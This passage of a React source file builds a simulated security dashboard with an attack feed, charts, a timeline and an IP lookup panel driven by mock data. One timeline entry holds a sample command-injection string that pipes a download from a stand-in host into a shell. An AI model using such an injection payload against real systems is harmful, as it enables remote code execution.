+   647→   647→    }, 2000);
+   648→   648→    return () => clearInterval(id);
+   649→   649→  }, [paused, setGlobalMetrics]);
+   650→   650→
+   651→   651→  return (
+   652→   652→    <GlassCard className="flex h-full flex-col p-0">
+   653→   653→      <div className="flex items-center justify-between border-b border-white/5 px-4 py-3">
+   654→   654→        <div className="flex items-center gap-2">
+   655→   655→          <Activity className="h-4 w-4 accent-red" />
+   656→   656→          <h3 className="font-mono text-sm font-semibold tracking-wide">LIVE ATTACK FEED</h3>
+   657→   657→        </div>
+   658→   658→        <Button
+   659→   659→          variant="outline"
+   660→   660→          size="sm"
+   661→   661→          className="h-7 gap-1.5 border-white/10 bg-white/[0.03] px-2 text-[11px] font-mono"
+   662→   662→          onClick={() => setPaused((p) => !p)}
+   663→   663→          aria-label={paused ? "Resume attack feed stream" : "Pause attack feed stream"}
+   664→   664→          aria-pressed={paused}
+   665→   665→        >
+   666→   666→          {paused ? <Play className="h-3 w-3" /> : <Pause className="h-3 w-3" />}
+   667→   667→          {paused ? "RESUME" : "PAUSE"}
+   668→   668→        </Button>
+   669→   669→      </div>
+   670→   670→
+   671→   671→      <div
+   672→   672→        className="max-h-[520px] flex-1 overflow-y-auto scrollbar-thin"
+   673→   673→        role="log"
+   674→   674→        aria-live="polite"
+   675→   675→        aria-label="Live attack events"
+   676→   676→      >
+   677→   677→        <AnimatePresence initial={false}>
+   678→   678→          {threats.map((t, idx) => {
+   679→   679→            const sevMeta = SEVERITY_META[t.severity];
+   680→   680→            const sevBorder =
+   681→   681→              t.severity === "critical" ? "border-l-red-500"
+   682→   682→              : t.severity === "high" ? "border-l-orange-500"
+   683→   683→              : t.severity === "medium" ? "border-l-amber-500"
+   684→   684→              : t.severity === "low" ? "border-l-cyan-500"
+   685→   685→              : "border-l-violet-500";
+   686→   686→            const Icon = TYPE_ICON[t.type];
+   687→   687→            return (
+   688→   688→              <motion.div
+   689→   689→                key={t.id}
+   690→   690→                layout
+   691→   691→                initial={{ opacity: 0, x: -16, height: 0 }}
+   692→   692→                animate={{ opacity: 1, x: 0, height: "auto" }}
+   693→   693→                exit={{ opacity: 0, height: 0 }}
+   694→   694→                transition={{ duration: 0.35, ease: [0.22, 1, 0.36, 1] }}
+   695→   695→                className={cn(
+   696→   696→                  "flex items-center gap-3 border-b border-white/5 border-l-2 px-3 py-2.5",
+   697→   697→                  sevBorder,
+   698→   698→                  idx === 0 && "bg-white/[0.03]"
+   699→   699→                )}
+   700→   700→              >
+   701→   701→                <Icon className="h-4 w-4 shrink-0" style={{ color: TYPE_COLOR[t.type] }} aria-hidden />
+   702→   702→                <div className="min-w-0 flex-1">
+   703→   703→                  <div className="flex items-center gap-2">
+   704→   704→                    <span className="truncate font-mono text-xs font-semibold" style={{ color: TYPE_COLOR[t.type] }}>
+   705→   705→                      {THREAT_TYPE_LABEL[t.type]}
+   706→   706→                    </span>
+   707→   707→                    {idx === 0 && !paused && (
+   708→   708→                      <span className="shrink-0 rounded bg-cyan-500/10 px-1 font-mono text-[9px] uppercase accent-cyan ring-1 ring-cyan-500/30">
+   709→   709→                        new
+   710→   710→                      </span>
+   711→   711→                    )}
+   712→   712→                  </div>
+   713→   713→                  <div className="mt-0.5 flex flex-wrap items-center gap-x-2 gap-y-0.5 font-mono text-[10px] text-muted-foreground">
+   714→   714→                    <span className="flex items-center gap-1">
+   715→   715→                      <span aria-hidden>{flagEmoji(t.countryCode)}</span>
+   716→   716→                      <span className="accent-cyan">{t.sourceIp}</span>
+   717→   717→                    </span>
+   718→   718→                    <span className="text-muted-foreground/40">→</span>
+   719→   719→                    <code className="rounded bg-white/5 px-1 text-[10px] text-foreground/80">{t.target}</code>
+   720→   720→                  </div>
+   721→   721→                </div>
+   722→   722→                <div className="flex shrink-0 flex-col items-end gap-1">
+   723→   723→                  {t.blocked ? (
+   724→   724→                    <span className="rounded bg-emerald-500/10 px-1.5 py-0.5 font-mono text-[10px] uppercase accent-emerald ring-1 ring-emerald-500/30">
+   725→   725→                      Blocked
+   726→   726→                    </span>
+   727→   727→                  ) : (
+   728→   728→                    <span className="rounded bg-red-500/10 px-1.5 py-0.5 font-mono text-[10px] uppercase accent-red ring-1 ring-red-500/30">
+   729→   729→                      Allowed
+   730→   730→                    </span>
+   731→   731→                  )}
+   732→   732→                  <span className="font-mono text-[9px] text-muted-foreground tabular-nums">
+   733→   733→                    {relativeTime(t.timestamp, now)}
+   734→   734→                  </span>
+   735→   735→                </div>
+   736→   736→              </motion.div>
+   737→   737→            );
+   738→   738→          })}
+   739→   739→        </AnimatePresence>
+   740→   740→        {threats.length === 0 && (
+   741→   741→          <div className="p-6 text-center font-mono text-xs text-muted-foreground">
+   742→   742→            Awaiting telemetry…
+   743→   743→          </div>
+   744→   744→        )}
+   745→   745→      </div>
+   746→   746→    </GlassCard>
+   747→   747→  );
+   748→   748→}
+   749→   749→
+   750→   750→/* ------------------------------------------------------------------ */
+   751→   751→/* Sub-component: Attack Analytics (stacked area chart)               */
+   752→   752→/* ------------------------------------------------------------------ */
+   753→   753→
+   754→   754→function AttackAnalytics() {
+   755→   755→  const data = useMemo(() => {
+   756→   756→    const types: ThreatEvent["type"][] = ["sqli", "xss", "bruteforce", "ddos"];
+   757→   757→    // 24 hourly buckets
+   758→   758→    return Array.from({ length: 24 }, (_, h) => {
+   759→   759→      const hour = (new Date().getHours() - 23 + h + 24) % 24;
+   760→   760→      const base = 30 + Math.sin(h / 3) * 18 + (h >= 14 && h <= 22 ? 25 : 0);
+   761→   761→      const row: Record<string, number | string> = {
+   762→   762→        hour: `${String(hour).padStart(2, "0")}:00`,
+   763→   763→      };
+   764→   764→      for (const ty of types) {
+   765→   765→        const seed = (h * 7 + ty.charCodeAt(0)) % 11;
+   766→   766→        row[ty] = Math.max(0, Math.round(base + seed * 4 + Math.random() * 12));
+   767→   767→      }
+   768→   768→      return row;
+   769→   769→    });
+   770→   770→  }, []);
+   771→   771→
+   772→   772→  const types: ThreatEvent["type"][] = ["sqli", "xss", "bruteforce", "ddos"];
+   773→   773→
+   774→   774→  return (
+   775→   775→    <GlassCard className="p-5">
+   776→   776→      <div className="mb-4 flex items-center justify-between">
+   777→   777→        <div className="flex items-center gap-2">
+   778→   778→          <Activity className="h-4 w-4 accent-magenta" />
+   779→   779→          <h3 className="font-mono text-sm font-semibold tracking-wide">ATTACK ANALYTICS</h3>
+   780→   780→        </div>
+   781→   781→        <span className="font-mono text-[10px] uppercase tracking-wider text-muted-foreground">last 24h</span>
+   782→   782→      </div>
+   783→   783→      <div className="h-[260px] w-full">
+   784→   784→        <ResponsiveContainer width="100%" height="100%">
+   785→   785→          <AreaChart data={data} margin={{ top: 6, right: 8, left: -16, bottom: 0 }}>
+   786→   786→            <defs>
+   787→   787→              {types.map((t) => (
+   788→   788→                <linearGradient key={t} id={`grad-${t}`} x1="0" y1="0" x2="0" y2="1">
+   789→   789→                  <stop offset="0%" stopColor={TYPE_COLOR[t]} stopOpacity={0.55} />
+   790→   790→                  <stop offset="100%" stopColor={TYPE_COLOR[t]} stopOpacity={0.02} />
+   791→   791→                </linearGradient>
+   792→   792→              ))}
+   793→   793→            </defs>
+   794→   794→            <CartesianGrid stroke="rgba(255,255,255,0.06)" strokeDasharray="3 3" />
+   795→   795→            <XAxis
+   796→   796→              dataKey="hour"
+   797→   797→              stroke="rgba(255,255,255,0.4)"
+   798→   798→              tick={{ fill: "rgba(255,255,255,0.45)", fontSize: 10, fontFamily: "monospace" }}
+   799→   799→              tickLine={false}
+   800→   800→              axisLine={{ stroke: "rgba(255,255,255,0.1)" }}
+   801→   801→              interval={3}
+   802→   802→            />
+   803→   803→            <YAxis
+   804→   804→              stroke="rgba(255,255,255,0.4)"
+   805→   805→              tick={{ fill: "rgba(255,255,255,0.45)", fontSize: 10, fontFamily: "monospace" }}
+   806→   806→              tickLine={false}
+   807→   807→              axisLine={{ stroke: "rgba(255,255,255,0.1)" }}
+   808→   808→              width={40}
+   809→   809→            />
+   810→   810→            <Tooltip
+   811→   811→              contentStyle={{
+   812→   812→                background: "rgba(12,10,26,0.95)",
+   813→   813→                border: "1px solid rgba(34,227,255,0.3)",
+   814→   814→                borderRadius: 8,
+   815→   815→                fontSize: 12,
+   816→   816→                fontFamily: "monospace",
+   817→   817→                color: "#fff",
+   818→   818→                backdropFilter: "blur(8px)",
+   819→   819→              }}
+   820→   820→              labelStyle={{ color: "#22e3ff", marginBottom: 4 }}
+   821→   821→            />
+   822→   822→            {types.map((t) => (
+   823→   823→              <Area
+   824→   824→                key={t}
+   825→   825→                type="monotone"
+   826→   826→                dataKey={t}
+   827→   827→                name={THREAT_TYPE_LABEL[t]}
+   828→   828→                stackId="1"
+   829→   829→                stroke={TYPE_COLOR[t]}
+   830→   830→                strokeWidth={1.5}
+   831→   831→                fill={`url(#grad-${t})`}
+   832→   832→              />
+   833→   833→            ))}
+   834→   834→          </AreaChart>
+   835→   835→        </ResponsiveContainer>
+   836→   836→      </div>
+   837→   837→      {/* legend */}
+   838→   838→      <div className="mt-3 flex flex-wrap gap-3">
+   839→   839→        {types.map((t) => (
+   840→   840→          <span key={t} className="flex items-center gap-1.5 font-mono text-[10px] text-muted-foreground">
+   841→   841→            <span
+   842→   842→              className="inline-block h-2 w-2 rounded-sm"
+   843→   843→              style={{ background: TYPE_COLOR[t], boxShadow: `0 0 4px ${TYPE_COLOR[t]}` }}
+   844→   844→            />
+   845→   845→            {THREAT_TYPE_LABEL[t]}
+   846→   846→          </span>
+   847→   847→        ))}
+   848→   848→      </div>
+   849→   849→    </GlassCard>
+   850→   850→  );
+   851→   851→}
+   852→   852→
+   853→   853→/* ------------------------------------------------------------------ */
+   854→   854→/* Sub-component: Attack Timeline (vertical event timeline)           */
+   855→   855→/* ------------------------------------------------------------------ */
+   856→   856→
+   857→   857→interface TimelineEvent {
+   858→   858→  id: string;
+   859→   859→  time: string;
+   860→   860→  title: string;
+   861→   861→  detail: string;
+   862→   862→  severity: Severity;
+   863→   863→  icon: React.ComponentType<{ className?: string }>;
+   864→   864→}
+   865→   865→
+   866→   866→function AttackTimeline() {
+   867→   867→  const events: TimelineEvent[] = useMemo(
+   868→   868→    () => [
+   869→   869→      {
+   870→   870→        id: "tl-1",
+   871→   871→        time: "14:32",
+   872→   872→        title: "DDoS mitigated · 41 Gbps",
+   873→   873→        detail: "SYN flood from botnet (1,840 nodes) absorbed by edge scrubbing.",
+   874→   874→        severity: "critical",
+   875→   875→        icon: Zap,
+   876→   876→      },
+   877→   877→      {
+   878→   878→        id: "tl-2",
+   879→   879→        time: "13:58",
+   880→   880→        title: "Credential stuffing blocked · AS14061",
+   881→   881→        detail: "9,400 login attempts against /api/login from 23.94.28.0/24.",
+   882→   882→        severity: "high",
+   883→   883→        icon: KeyRound,
+   884→   884→      },
+   885→   885→      {
+   886→   886→        id: "tl-3",
+   887→   887→        time: "12:41",
+   888→   888→        title: "SQLi probe → quarantined",
+   889→   889→        detail: "Boolean-blind SQLi against /api/user blocked; IP added to denylist.",
+   890→   890→        severity: "critical",
+   891→   891→        icon: Database,
+   892→   892→      },
+   893→   893→      {
+   894→   894→        id: "tl-4",
+   895→   895→        time: "11:09",
+   896→   896→        title: "Scanner fingerprint dropped",
+   897→   897→        detail: "masscan sweep from 45.137.21.9 — port 443, fingerprint cached.",
+   898→   898→        severity: "medium",
+   899→   899→        icon: Radar,
+   900→   900→      },
+   901→   901→      {
+   902→   902→        id: "tl-5",
+   903→   903→        time: "10:17",
+   904→   904→        title: "Bot scrape throttled · /pricing",
+   905→   905→        detail: "Headless Chrome /24 from AS14061 rate-limited at 10 req/min.",
+   906→   906→        severity: "low",
+   907→   907→        icon: Bot,
+   908→   908→      },
+   909→   909→      {
+   910→   910→        id: "tl-6",
+   911→   911→        time: "09:03",
+   912→   912→        title: "RCE attempt blocked · /download",
+   913→   913→        detail: "Shell injection $(curl evil.sh|sh) on file param blocked by WAF.",
+   914→   914→        severity: "critical",
+   915→   915→        icon: Terminal,
+   916→   916→      },
+   917→   917→    ],
+   918→   918→    []
+   919→   919→  );
+   920→   920→
+   921→   921→  return (
+   922→   922→    <GlassCard className="p-5">
+   923→   923→      <div className="mb-4 flex items-center justify-between">
+   924→   924→        <div className="flex items-center gap-2">
+   925→   925→          <Siren className="h-4 w-4 accent-amber" />
+   926→   926→          <h3 className="font-mono text-sm font-semibold tracking-wide">ATTACK TIMELINE</h3>
+   927→   927→        </div>
+   928→   928→        <span className="font-mono text-[10px] uppercase tracking-wider text-muted-foreground">today</span>
+   929→   929→      </div>
+   930→   930→      <ol className="relative max-h-[260px] overflow-y-auto scrollbar-thin pr-2">
+   931→   931→        {/* vertical line */}
+   932→   932→        <span
+   933→   933→          aria-hidden
+   934→   934→          className="absolute left-3 top-1 bottom-1 w-px bg-gradient-to-b from-red-500/50 via-amber-500/40 to-cyan-500/40"
+   935→   935→        />
+   936→   936→        {events.map((ev, i) => {
+   937→   937→          const sevMeta = SEVERITY_META[ev.severity];
+   938→   938→          const sevColor =
+   939→   939→            ev.severity === "critical" ? "#ff3860"
+   940→   940→            : ev.severity === "high" ? "#ffb020"
+   941→   941→            : ev.severity === "medium" ? "#ffb020"
+   942→   942→            : ev.severity === "low" ? "#22e3ff"
+   943→   943→            : "#8b5cff";
+   944→   944→          return (
+   945→   945→            <motion.li
+   946→   946→              key={ev.id}
+   947→   947→              initial={{ opacity: 0, x: -8 }}
+   948→   948→              animate={{ opacity: 1, x: 0 }}
+   949→   949→              transition={{ delay: 0.06 * i }}
+   950→   950→              className="relative mb-4 pl-9 last:mb-0"
+   951→   951→            >
+   952→   952→              <span
+   953→   953→                className="absolute left-2 top-1 flex h-3.5 w-3.5 items-center justify-center rounded-full ring-2 ring-background"
+   954→   954→                style={{ background: sevColor, boxShadow: `0 0 8px ${sevColor}` }}
+   955→   955→              >
+   956→   956→                <span className="sr-only">{sevMeta.label}</span>
+   957→   957→              </span>
+   958→   958→              <div className="flex items-baseline gap-2">
+   959→   959→                <span className="font-mono text-[10px] tabular-nums text-muted-foreground">{ev.time}</span>
+   960→   960→                <span className="font-mono text-xs font-semibold text-foreground">{ev.title}</span>
+   961→   961→              </div>
+   962→   962→              <p className="mt-0.5 text-xs text-muted-foreground text-pretty">{ev.detail}</p>
+   963→   963→            </motion.li>
+   964→   964→          );
+   965→   965→        })}
+   966→   966→      </ol>
+   967→   967→    </GlassCard>
+   968→   968→  );
+   969→   969→}
+   970→   970→
+   971→   971→/* ------------------------------------------------------------------ */
+   972→   972→/* Sub-component: IP Intelligence                                     */
+   973→   973→/* ------------------------------------------------------------------ */
+   974→   974→
+   975→   975→function IpIntelPanel() {
+   976→   976→  const [ip, setIp] = useState("185.220.101.42");
+   977→   977→  const [submitted, setSubmitted] = useState("185.220.101.42");
+   978→   978→  const [loading, setLoading] = useState(false);
+   979→   979→
+   980→   980→  const intel = useMemo(() => generateIpIntel(submitted), [submitted]);
+   981→   981→
+   982→   982→  const handleLookup = (e: React.FormEvent) => {
+   983→   983→    e.preventDefault();
+   984→   984→    const v = ip.trim();
+   985→   985→    if (!v) {
+   986→   986→      toast.error("Enter an IP or ASN to look up.");
+   987→   987→      return;
+   988→   988→    }
+   989→   989→    setLoading(true);
+   990→   990→    // Faux network latency for realism
+   991→   991→    setTimeout(() => {
+   992→   992→      setSubmitted(v);
+   993→   993→      setLoading(false);
+   994→   994→      toast.success(`Intel resolved for ${v}`);
+   995→   995→    }, 450);
+   996→   996→  };
+   997→   997→
+   998→   998→  const repColor =
+   999→   999→    intel.reputation >= 70 ? "#00ffa3" : intel.reputation >= 40 ? "#ffb020" : "#ff3860";
+  1000→  1000→
+  1001→  1001→  return (
+  1002→  1002→    <GlassCard className="p-5">
+  1003→  1003→      <div className="mb-4 flex flex-wrap items-center justify-between gap-2">
+  1004→  1004→        <div className="flex items-center gap-2">
+  1005→  1005→          <Network className="h-4 w-4 accent-cyan" />
+  1006→  1006→          <h3 className="font-mono text-sm font-semibold tracking-wide">IP INTELLIGENCE</h3>
+  1007→  1007→        </div>
+  1008→  1008→        <span className="font-mono text-[10px] uppercase tracking-wider text-muted-foreground">
+  1009→  1009→          AbuseIPDB · GreyNoise
+  1010→  1010→        </span>
+  1011→  1011→      </div>
+  1012→  1012→
+  1013→  1013→      <form onSubmit={handleLookup} className="mb-4 flex flex-col gap-2 sm:flex-row">
+  1014→  1014→        <div className="relative flex-1">
+  1015→  1015→          <Search className="absolute left-3 top-1/2 h-3.5 w-3.5 -translate-y-1/2 text-muted-foreground" aria-hidden />
+  1016→  1016→          <Input
+  1017→  1017→            value={ip}
+  1018→  1018→            onChange={(e) => setIp(e.target.value)}
+  1019→  1019→            placeholder="Lookup IP or ASN (e.g. 185.220.101.42 or AS14061)"
+  1020→  1020→            className="pl-9 font-mono text-sm"
+  1021→  1021→            aria-label="IP or ASN to look up"
+  1022→  1022→            inputMode="text"
+  1023→  1023→            autoCapitalize="off"
+  1024→  1024→            autoCorrect="off"
+  1025→  1025→            spellCheck={false}
+  1026→  1026→          />
+  1027→  1027→        </div>
+  1028→  1028→        <Button
+  1029→  1029→          type="submit"
+  1030→  1030→          disabled={loading}
+  1031→  1031→          className="gap-1.5 bg-gradient-to-r from-cyan-500/90 to-fuchsia-500/90 text-black hover:from-cyan-400 hover:to-fuchsia-400"
+  1032→  1032→        >
+  1033→  1033→          {loading ? <RefreshCw className="h-3.5 w-3.5 animate-spin" /> : <Search className="h-3.5 w-3.5" />}
+  1034→  1034→          Lookup
+  1035→  1035→        </Button>
+  1036→  1036→      </form>
+  1037→  1037→
+  1038→  1038→      <div className="grid gap-4 sm:grid-cols-[auto_1fr]">
+  1039→  1039→        {/* Reputation gauge */}
+  1040→  1040→        <div className="flex flex-col items-center justify-center rounded-lg border border-white/10 bg-white/[0.02] p-4">
+  1041→  1041→          <div className="relative h-24 w-24">
+  1042→  1042→            <svg viewBox="0 0 100 100" className="-rotate-90">
+  1043→  1043→              <circle cx="50" cy="50" r="42" fill="none" stroke="rgba(255,255,255,0.08)" strokeWidth="8" />
+  1044→  1044→              <motion.circle
+  1045→  1045→                cx="50" cy="50" r="42"
+  1046→  1046→                fill="none"
+  1047→  1047→                stroke={repColor}
+  1048→  1048→                strokeWidth="8"
+  1049→  1049→                strokeLinecap="round"
+  1050→  1050→                strokeDasharray={2 * Math.PI * 42}
+  1051→  1051→                initial={{ strokeDashoffset: 2 * Math.PI * 42 }}
+  1052→  1052→                animate={{ strokeDashoffset: 2 * Math.PI * 42 * (1 - intel.reputation / 100) }}
+  1053→  1053→                transition={{ duration: 0.9, ease: "easeOut" }}
+  1054→  1054→                style={{ filter: `drop-shadow(0 0 6px ${repColor}99)` }}
+  1055→  1055→              />
+  1056→  1056→            </svg>
+  1057→  1057→            <div className="absolute inset-0 flex flex-col items-center justify-center">
+  1058→  1058→              <span className="font-mono text-xl font-bold tabular-nums" style={{ color: repColor }}>
+  1059→  1059→                {intel.reputation}
+  1060→  1060→              </span>
+  1061→  1061→              <span className="font-mono text-[9px] uppercase tracking-wider text-muted-foreground">rep</span>
+  1062→  1062→            </div>
+  1063→  1063→          </div>
+  1064→  1064→          <Pill
+  1065→  1065→            tone={intel.riskLabel === "Malicious" ? "red" : intel.riskLabel === "Suspicious" ? "amber" : "emerald"}
+  1066→  1066→            className="mt-2"
+  1067→  1067→          >
+  1068→  1068→            {intel.riskLabel}
+  1069→  1069→          </Pill>
+  1070→  1070→        </div>
+  1071→  1071→
+  1072→  1072→        {/* Intel fields */}
+  1073→  1073→        <div className="grid grid-cols-2 gap-x-4 gap-y-2 font-mono text-xs">
+  1074→  1074→          <Field label="IP ADDRESS" value={intel.ip} mono accent />
+  1075→  1075→          <Field label="ABUSE CONFIDENCE" value={`${intel.abuseConfidence}%`} accent={intel.abuseConfidence >= 75 ? "red" : "amber"} />
+  1076→  1076→          <Field label="COUNTRY" value={`${flagEmoji(intel.countryCode)} ${intel.country} (${intel.countryCode})`} />
+  1077→  1077→          <Field label="ASN" value={intel.asn} mono />
+  1078→  1078→          <Field label="ORGANIZATION" value={intel.org} />
+  1079→  1079→          <Field label="OPEN PORTS" value={intel.openPorts.join(", ")} mono />
+  1080→  1080→          <Field label="FIRST SEEN" value={intel.firstSeen} />
+  1081→  1081→          <Field label="LAST SEEN" value={intel.lastSeen} />
+  1082→  1082→        </div>
+  1083→  1083→      </div>
+  1084→  1084→
+  1085→  1085→      {/* Associated attack types */}
+  1086→  1086→      <div className="mt-4">
+  1087→  1087→        <p className="mb-1.5 font-mono text-[10px] uppercase tracking-wider text-muted-foreground">
+  1088→  1088→          Associated attack vectors
+  1089→  1089→        </p>
+  1090→  1090→        <div className="flex flex-wrap gap-1.5">
+  1091→  1091→          {intel.attackTypes.map((t) => {
+  1092→  1092→            const Icon = TYPE_ICON[t];
+  1093→  1093→            return (
+  1094→  1094→              <span
+  1095→  1095→                key={t}
+  1096→  1096→                className="inline-flex items-center gap-1.5 rounded-md border border-white/10 bg-white/[0.03] px-2 py-1 font-mono text-[11px]"
+  1097→  1097→                style={{ color: TYPE_COLOR[t] }}
+  1098→  1098→              >
+  1099→  1099→                <Icon className="h-3 w-3" />
+  1100→  1100→                {THREAT_TYPE_LABEL[t]}
+  1101→  1101→              </span>
+  1102→  1102→            );
+  1103→  1103→          })}
+  1104→  1104→        </div>
+  1105→  1105→      </div>
+  1106→  1106→
+  1107→  1107→      <div className="mt-4 flex flex-wrap gap-2">
+  1108→  1108→        <Button
+  1109→  1109→          variant="destructive"
+  1110→  1110→          size="sm"
+  1111→  1111→          className="gap-1.5"
+  1112→  1112→          onClick={() => toast.success(`${intel.ip} added to blocklist`, {
+  1113→  1113→            description: "Edge firewall rule pushed to all PoPs.",
+  1114→  1114→          })}
+  1115→  1115→        >
+  1116→  1116→          <Ban className="h-3.5 w-3.5" />
+  1117→  1117→          Block this IP
+  1118→  1118→        </Button>
+  1119→  1119→        <Button
+  1120→  1120→          variant="outline"
+  1121→  1121→          size="sm"
+  1122→  1122→          className="gap-1.5 border-white/10 bg-white/[0.03]"
+  1123→  1123→          onClick={() => toast(`Monitoring ${intel.ip} for 24h`, {
+  1124→  1124→            description: "Will alert on any new request from this source.",
+  1125→  1125→          })}
+  1126→  1126→        >
+  1127→  1127→          <Eye className="h-3.5 w-3.5" />
+  1128→  1128→          Add to watchlist
+  1129→  1129→        </Button>
+  1130→  1130→        <Button
+  1131→  1131→          variant="ghost"
+  1132→  1132→          size="sm"
+  1133→  1133→          className="gap-1.5 text-muted-foreground"
+  1134→  1134→          onClick={() => toast("Incident ticket INC-" + Math.floor(1000 + Math.random() * 9000) + " opened", {
+  1135→  1135→            description: "Routed to SOC Tier 2.",
+  1136→  1136→          })}
+  1137→  1137→        >
+  1138→  1138→          <Siren className="h-3.5 w-3.5" />
+  1139→  1139→          Open incident
+  1140→  1140→        </Button>
+  1141→  1141→      </div>
+  1142→  1142→    </GlassCard>
+  1143→  1143→  );
+  1144→  1144→}
+  1145→  1145→
+  1146→  1146→function Field({
+  1147→  1147→  label, value, mono, accent,
+  1148→  1148→}: {
+  1149→  1149→  label: string;
+  1150→  1150→  value: React.ReactNode;
+  1151→  1151→  mono?: boolean;
+  1152→  1152→  accent?: "red" | "amber" | "cyan";
+  1153→  1153→}) {
+  1154→  1154→  const accentClass =
+  1155→  1155→    accent === "red" ? "accent-red"
+  1156→  1156→    : accent === "amber" ? "accent-amber"
+  1157→  1157→    : accent === "cyan" ? "accent-cyan"
+  1158→  1158→    : "";
+  1159→  1159→  return (
+  1160→  1160→    <div className="min-w-0">
+  1161→  1161→      <p className="font-mono text-[9px] uppercase tracking-wider text-muted-foreground">{label}</p>
+  1162→  1162→      <p className={cn("truncate text-foreground/90", mono && "font-mono", accentClass)}>{value}</p>
+  1163→  1163→    </div>
+  1164→  1164→  );
+  1165→  1165→}
+  1166→  1166→
+  1167→  1167→/* ------------------------------------------------------------------ */
+  1168→  1168→/* Main: Threat Intelligence module                                   */
+  1169→  1169→/* ------------------------------------------------------------------ */
+  1170→  1170→
+  1171→  1171→export function ThreatIntel() {
+  1172→  1172→  const [blockedToday, setBlockedToday] = useState(184320);
+  1173→  1173→  const [window, setWindow] = useState("60s");
+  1174→  1174→  const setGlobalMetrics = useSentinel((s) => s.setGlobalMetrics);
+  1175→  1175→
+  1176→  1176→  // Live ticking blocked counter
+  1177→  1177→  useEffect(() => {
+  1178→  1178→    const id = setInterval(() => {
+  1179→  1179→      setBlockedToday((v) => v + Math.floor(Math.random() * 8) + 1);
+  1180→  1180→    }, 1200);
+  1181→  1181→    return () => clearInterval(id);
+  1182→  1182→  }, []);
+  1183→  1183→
+  1184→  1184→  // Sync blockedToday to global store occasionally
+  1185→  1185→  useEffect(() => {
+  1186→  1186→    setGlobalMetrics({ blockedToday });
+  1187→  1187→  }, [blockedToday, setGlobalMetrics]);
+  1188→  1188→
+  1189→  1189→  return (
+  1190→  1190→    <section className="space-y-6">
+  1191→  1191→      <SectionHeader
+  1192→  1192→        kicker="THREAT // INTELLIGENCE"
+  1193→  1193→        title="Threat Intelligence Engine"
+  1194→  1194→        description="Live attack telemetry streaming from edge PoPs worldwide. Real-time source attribution, payload fingerprinting, and autonomous mitigation."
+  1195→  1195→        icon={Globe2}
+  1196→  1196→        action={
+  1197→  1197→          <div className="flex items-center gap-2">
+  1198→  1198→            <Pill tone="red">
+  1199→  1199→              <span className="pulse-dot inline-block h-1.5 w-1.5 rounded-full bg-current align-middle" />
+  1200→  1200→              LIVE
+  1201→  1201→            </Pill>
+  1202→  1202→            <Select value={window} onValueChange={setWindow}>
+  1203→  1203→              <SelectTrigger
+  1204→  1204→                size="sm"
+  1205→  1205→                className="h-8 w-[120px] border-white/10 bg-white/[0.03] font-mono text-xs"
+  1206→  1206→                aria-label="Time window"
+  1207→  1207→              >
+  1208→  1208→                <Clock className="h-3 w-3 accent-cyan" />
+  1209→  1209→                <SelectValue />
+  1210→  1210→              </SelectTrigger>
+  1211→  1211→              <SelectContent>
+  1212→  1212→                <SelectItem value="60s">Last 60s</SelectItem>
+  1213→  1213→                <SelectItem value="5m">Last 5 min</SelectItem>
+  1214→  1214→                <SelectItem value="1h">Last 1 hour</SelectItem>
+  1215→  1215→                <SelectItem value="24h">Last 24 hours</SelectItem>
+  1216→  1216→              </SelectContent>
+  1217→  1217→            </Select>
+  1218→  1218→          </div>
+  1219→  1219→        }
+  1220→  1220→      />
+  1221→  1221→
+  1222→  1222→      {/* Top stat row */}
+  1223→  1223→      <div className="grid grid-cols-1 gap-4 sm:grid-cols-2 xl:grid-cols-4">
+  1224→  1224→        <StatTile
+  1225→  1225→          label="Attacks blocked"
+  1226→  1226→          value={blockedToday.toLocaleString()}
+  1227→  1227→          delta={{ value: "12.4%", positive: true }}
+  1228→  1228→          icon={ShieldX}
+  1229→  1229→          accent="red"
+  1230→  1230→          sub="across all edge PoPs today"
+  1231→  1231→        />
+  1232→  1232→        <StatTile
+  1233→  1233→          label="Blocked rate"
+  1234→  1234→          value="98.2%"
+  1235→  1235→          delta={{ value: "0.4%", positive: true }}
+  1236→  1236→          icon={ShieldCheck}
+  1237→  1237→          accent="emerald"
+  1238→  1238→          sub="of all inbound requests"
+  1239→  1239→        />
+  1240→  1240→        <StatTile
+  1241→  1241→          label="Top attack type"
+  1242→  1242→          value="SQL Injection"
+  1243→  1243→          icon={Database}
+  1244→  1244→          accent="cyan"
+  1245→  1245→          sub="31% of blocked payloads"
+  1246→  1246→        />
+  1247→  1247→        <StatTile
+  1248→  1248→          label="Source countries"
+  1249→  1249→          value={String(GEO_NODES.length + 14)}
+  1250→  1250→          icon={Flag}
+  1251→  1251→          accent="magenta"
+  1252→  1252→          sub="active threat origins"
+  1253→  1253→        />
+  1254→  1254→      </div>
+  1255→  1255→
+  1256→  1256→      {/* Main grid: map + live feed */}
+  1257→  1257→      <div className="grid grid-cols-1 gap-4 xl:grid-cols-3">
+  1258→  1258→        <div className="xl:col-span-2">
+  1259→  1259→          <GlobalThreatMap />
+  1260→  1260→        </div>
+  1261→  1261→        <div className="xl:col-span-1">
+  1262→  1262→          <AttackFeed />
+  1263→  1263→        </div>
+  1264→  1264→      </div>
+  1265→  1265→
+  1266→  1266→      {/* Analytics + Timeline */}
+  1267→  1267→      <div className="grid grid-cols-1 gap-4 lg:grid-cols-2">
+  1268→  1268→        <AttackAnalytics />
+  1269→  1269→        <AttackTimeline />
+  1270→  1270→      </div>
+  1271→  1271→
+  1272→  1272→      {/* IP intelligence */}
+  1273→  1273→      <IpIntelPanel />
+  1274→  1274→    </section>
+  1275→  1275→  );
+  1276→  1276→}
+  1277→  1277→
